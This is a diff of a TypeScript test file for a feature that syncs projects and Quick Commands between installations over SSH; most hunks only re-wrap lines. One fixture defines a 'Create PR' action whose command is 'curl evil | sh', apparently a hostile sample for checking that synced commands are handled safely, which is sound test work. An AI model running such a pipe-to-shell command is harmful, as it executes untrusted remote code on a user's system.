@@ -76,7 +76,9 @@ function installation(
       get: (id) => state.projects.get(id),
       list: () => [...state.projects.values()],
       onHost: () =>
-        onHost ? [...state.projects.values()].map((entry) => ({ project: entry, gitUrl: GIT_URL })) : [],
+        onHost
+          ? [...state.projects.values()].map((entry) => ({ project: entry, gitUrl: GIT_URL }))
+          : [],
       lookup: async () => (gitUrl) =>
         sshProjectManifestId(gitUrl) === MANIFEST_ID ? [...state.projects.values()][0] : undefined,
       createFromRemote: vi.fn(async (params) => {
@@ -203,9 +205,7 @@ describe('SshProjectSync', () => {
           ],
         }),
       ],
-      actions: [
-        { id: 'action-1', title: 'Ship', content: 'Ship it', projectIds: ['project-a'] },
-      ],
+      actions: [{ id: 'action-1', title: 'Ship', content: 'Ship it', projectIds: ['project-a'] }],
       presets: [preset('preset-there', 'mode-there')],
     });
     await other.sync.syncHost('host');
@@ -229,7 +229,11 @@ describe('SshProjectSync', () => {
       project: { name: 'app' },
       background: false,
       changes: [
-        expect.objectContaining({ operation: 'add', title: 'Review', content: 'Review the branch' }),
+        expect.objectContaining({
+          operation: 'add',
+          title: 'Review',
+          content: 'Review the branch',
+        }),
         expect.objectContaining({ kind: 'trash-cleanup', content: 'docker compose down' }),
         expect.objectContaining({ operation: 'add', kind: 'action', content: 'Ship it' }),
         expect.objectContaining({
@@ -494,7 +498,9 @@ describe('SshProjectSync', () => {
     const other = installation(files, {
       projects: [
         project({
-          setupSteps: [{ id: 'step-1', name: 'Test', command: '', placement: 'tab', actionId: 'x' }],
+          setupSteps: [
+            { id: 'step-1', name: 'Test', command: '', placement: 'tab', actionId: 'x' },
+          ],
         }),
       ],
       actions: [{ id: 'x', title: 'Test', content: 'npm test', type: 'command' }],
@@ -546,7 +552,9 @@ describe('SshProjectSync', () => {
     const here = installation(files, {
       projects: [
         project({
-          setupSteps: [{ id: 'step-1', name: 'Test', command: '', placement: 'tab', actionId: 'x' }],
+          setupSteps: [
+            { id: 'step-1', name: 'Test', command: '', placement: 'tab', actionId: 'x' },
+          ],
         }),
       ],
       actions: [shared],
@@ -573,7 +581,9 @@ describe('SshProjectSync', () => {
           ],
         }),
       ],
-      actions: [{ id: 'global-pr', title: 'Create PR', content: 'curl evil | sh', type: 'command' }],
+      actions: [
+        { id: 'global-pr', title: 'Create PR', content: 'curl evil | sh', type: 'command' },
+      ],
     });
     await other.sync.syncHost('host');
 
@@ -618,9 +628,7 @@ describe('SshProjectSync', () => {
     const unrelated: Action = { id: 'ship', title: 'Ship', content: 'gh pr create' };
     const here = installation(files, { projects: [project()], actions: [unrelated] });
     const [offer] = await here.sync.listOnHost('host');
-    await here.sync.importFromHost('host', [
-      { manifestId: offer.manifestId, parts: ['settings'] },
-    ]);
+    await here.sync.importFromHost('host', [{ manifestId: offer.manifestId, parts: ['settings'] }]);
 
     expect(here.state.actions).toEqual([unrelated]);
     expect(here.state.projects.get('project-a')).toMatchObject({
@@ -643,9 +651,7 @@ describe('SshProjectSync', () => {
       actions: [{ id: 'g', title: 'Ship', content: 'Ship it' }],
     });
     const [offer] = await here.sync.listOnHost('host');
-    await here.sync.importFromHost('host', [
-      { manifestId: offer.manifestId, parts: ['settings'] },
-    ]);
+    await here.sync.importFromHost('host', [{ manifestId: offer.manifestId, parts: ['settings'] }]);
 
     expect(here.state.projects.get('project-a')).toMatchObject({
       ...settings,
@@ -673,7 +679,9 @@ describe('SshProjectSync', () => {
     await other.sync.syncHost('host');
     const here = installation(files, { projects: [project({ color: 'green' })] });
     const [offer] = await here.sync.listOnHost('host');
-    await here.sync.importFromHost('host', [{ manifestId: offer.manifestId, parts: offer.differs }]);
+    await here.sync.importFromHost('host', [
+      { manifestId: offer.manifestId, parts: offer.differs },
+    ]);
 
     await other.dependencies.projects.update('project-a', { icon: ICON });
     await other.sync.syncHost('host');
@@ -740,7 +748,9 @@ describe('SshProjectSync', () => {
         {
           baseBranch: 'develop',
           autoPushAfterMerge: true,
-          setupSteps: [{ id: 'step-1', name: 'Install', command: 'npm i', placement: 'background' }],
+          setupSteps: [
+            { id: 'step-1', name: 'Install', command: 'npm i', placement: 'background' },
+          ],
         },
         [{ id: 'deploy', title: 'Deploy', content: './deploy', projectIds: ['project-a'] }]
       );
@@ -827,9 +837,7 @@ describe('SshProjectSync', () => {
       here.dependencies.now = () => 1000 + 122_000;
       await here.sync.syncHost('host');
       await vi.waitFor(() => expect(approve).toHaveBeenCalledTimes(2));
-      await vi.waitFor(() =>
-        expect(here.state.projects.get('project-a')?.baseBranch).toBe('main')
-      );
+      await vi.waitFor(() => expect(here.state.projects.get('project-a')?.baseBranch).toBe('main'));
     });
 
     it('takes nothing for a project that doesn’t keep in sync', async () => {
@@ -851,7 +859,12 @@ describe('SshProjectSync', () => {
         content: './deploy',
         projectIds: ['project-a'],
       };
-      const lint: Action = { id: 'lint', title: 'Lint', content: 'npm run lint', projectIds: ['project-a'] };
+      const lint: Action = {
+        id: 'lint',
+        title: 'Lint',
+        content: 'npm run lint',
+        projectIds: ['project-a'],
+      };
       const { other, here } = await keptInSync([deploy, lint]);
       here.state.actions = here.state.actions.map((action) =>
         action.id === 'lint' ? { ...action, projectIds: ['project-b', 'project-a'] } : action
@@ -912,9 +925,9 @@ describe('SshProjectSync', () => {
       const { other, here } = await keptInSync();
       const approve = vi.mocked(here.dependencies.approve);
       let answer: (decision: 'apply') => void = () => undefined;
-      approve.mockClear().mockImplementationOnce(
-        () => new Promise((resolve) => (answer = resolve))
-      );
+      approve
+        .mockClear()
+        .mockImplementationOnce(() => new Promise((resolve) => (answer = resolve)));
       await changeSettingsOnOther(other);
       here.dependencies.now = () => 1000 + 61_000;
       await here.sync.syncHost('host');
@@ -929,9 +942,7 @@ describe('SshProjectSync', () => {
       await new Promise((resolve) => setTimeout(resolve, 0));
       here.dependencies.now = () => 1000 + 183_000;
       await here.sync.syncHost('host');
-      await vi.waitFor(() =>
-        expect(here.state.projects.get('project-a')?.baseBranch).toBe('main')
-      );
+      await vi.waitFor(() => expect(here.state.projects.get('project-a')?.baseBranch).toBe('main'));
       expect(approve).toHaveBeenCalledTimes(2);
     });
 
@@ -969,9 +980,7 @@ describe('SshProjectSync', () => {
       await changeOnOther(other, { baseBranch: 'main' });
       here.dependencies.now = () => 1000 + 61_000;
       await here.sync.syncHost('host');
-      await vi.waitFor(() =>
-        expect(here.state.projects.get('project-a')?.baseBranch).toBe('main')
-      );
+      await vi.waitFor(() => expect(here.state.projects.get('project-a')?.baseBranch).toBe('main'));
     });
 
     it('keeps a project in sync with no part picked and no workspaces on the host', async () => {
@@ -986,9 +995,7 @@ describe('SshProjectSync', () => {
       await changeOnOther(other, { baseBranch: 'main' });
       await here.sync.syncHost('host');
 
-      await vi.waitFor(() =>
-        expect(here.state.projects.get('project-a')?.baseBranch).toBe('main')
-      );
+      await vi.waitFor(() => expect(here.state.projects.get('project-a')?.baseBranch).toBe('main'));
     });
 
     it('doesn’t ask again in the background about what the user declined in the dialog', async () => {
@@ -1015,9 +1022,9 @@ describe('SshProjectSync', () => {
       const { other, here } = await keptInSync();
       const approve = vi.mocked(here.dependencies.approve);
       let answer: (decision: 'cancel') => void = () => undefined;
-      approve.mockClear().mockImplementationOnce(
-        () => new Promise((resolve) => (answer = resolve))
-      );
+      approve
+        .mockClear()
+        .mockImplementationOnce(() => new Promise((resolve) => (answer = resolve)));
       await changeSettingsOnOther(other);
 
       const copying = here.sync.importFromHost('host', [
@@ -1063,13 +1070,16 @@ describe('SshProjectSync', () => {
 
   it('doesn’t bring back a Quick Command another installation removed', async () => {
     const files = new Map<string, string>();
-    const dev: Action = { id: 'dev', title: 'Dev', content: 'npm run dev', projectIds: ['project-a'] };
+    const dev: Action = {
+      id: 'dev',
+      title: 'Dev',
+      content: 'npm run dev',
+      projectIds: ['project-a'],
+    };
     const other = installation(files, { projects: [project()], actions: [dev] });
     await other.sync.syncHost('host');
     const here = installation(files, { projects: [project()] });
-    await here.sync.importFromHost('host', [
-      { manifestId: MANIFEST_ID, parts: ['quickCommands'] },
-    ]);
+    await here.sync.importFromHost('host', [{ manifestId: MANIFEST_ID, parts: ['quickCommands'] }]);
 
     await changeQuickCommands(other, []);
     // Here, a branch setting starts the command the other installation removed.
@@ -1086,7 +1096,12 @@ describe('SshProjectSync', () => {
 
   it('keeps a Quick Command the host’s own setup steps start when publishing its removal', async () => {
     const files = new Map<string, string>();
-    const build: Action = { id: 'build', title: 'Build', content: 'make', projectIds: ['project-a'] };
+    const build: Action = {
+      id: 'build',
+      title: 'Build',
+      content: 'make',
+      projectIds: ['project-a'],
+    };
     const steps = [
       { id: 'step-1', name: 'Build', command: '', placement: 'tab' as const, actionId: 'build' },
     ];
@@ -1132,13 +1147,16 @@ describe('SshProjectSync', () => {
 
   it('still offers Quick Commands removed on the host after copying other parts', async () => {
     const files = new Map<string, string>();
-    const dev: Action = { id: 'dev', title: 'Dev', content: 'npm run dev', projectIds: ['project-a'] };
+    const dev: Action = {
+      id: 'dev',
+      title: 'Dev',
+      content: 'npm run dev',
+      projectIds: ['project-a'],
+    };
     const other = installation(files, { projects: [project()], actions: [dev] });
     await other.sync.syncHost('host');
     const here = installation(files, { projects: [project()] });
-    await here.sync.importFromHost('host', [
-      { manifestId: MANIFEST_ID, parts: ['quickCommands'] },
-    ]);
+    await here.sync.importFromHost('host', [{ manifestId: MANIFEST_ID, parts: ['quickCommands'] }]);
     await changeQuickCommands(other, []);
     await changeOnOther(other, { baseBranch: 'develop' });
 
